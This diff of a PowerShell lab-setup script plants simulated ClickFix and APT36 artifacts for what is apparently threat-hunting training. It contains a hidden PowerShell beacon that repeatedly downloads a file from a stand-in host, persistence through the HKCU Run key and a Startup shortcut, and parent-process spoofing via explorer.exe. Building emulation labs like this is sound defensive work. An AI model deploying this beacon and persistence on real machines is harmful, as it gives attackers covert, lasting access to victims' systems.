@@ -23,7 +23,7 @@ Copy-Item "$LAB\samples\clickfix\verify.html" "$UHOME\AppData\Local\Temp\verify.
 # ---- ClickFix beacon: dropped as a Startup shortcut so Explorer launches it
 # at logon (parent = explorer.exe). Also arm HKCU Run as persistence evidence.
 $run = 'HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run'
-$beaconArgs = '-w hidden -nop -c "while($true){try{iwr http://cdn-update-sync.example/b/syncsvc.bin -UseBasicParsing|Out-Null}catch{};Start-Sleep 90}"'
+$beaconArgs = '-w hidden -nop -c "while($true){try{iwr http://cdn-update-sync.example/b/syncsvc.bin -UseBasicParsing|Out-Null}catch{};Start-Sleep 60}"'
 Set-ItemProperty $run -Name 'SyncSvc' -Value "powershell.exe $beaconArgs" -EA SilentlyContinue
 $lnk = "$startup\SyncCheck.lnk"
 if (-not (Test-Path $lnk)) {
@@ -37,7 +37,8 @@ if (-not (Test-Path $lnk)) {
 # Start one beacon now so the lab is hot on this very first logon too.
 if (-not (Get-CimInstance Win32_Process -Filter "Name='powershell.exe'" -EA SilentlyContinue |
           Where-Object { $_.CommandLine -like '*syncsvc.bin*' })) {
-  Start-Process powershell.exe -ArgumentList $beaconArgs -WindowStyle Hidden -EA SilentlyContinue
+  # launch via the Explorer shell so the beacon's parent is explorer.exe (as in a real ClickFix paste)
+  Start-Process explorer.exe -ArgumentList "`"$lnk`"" -EA SilentlyContinue
 }
 
 # ---- SideCopy / APT36 user artifacts ---------------------------------------
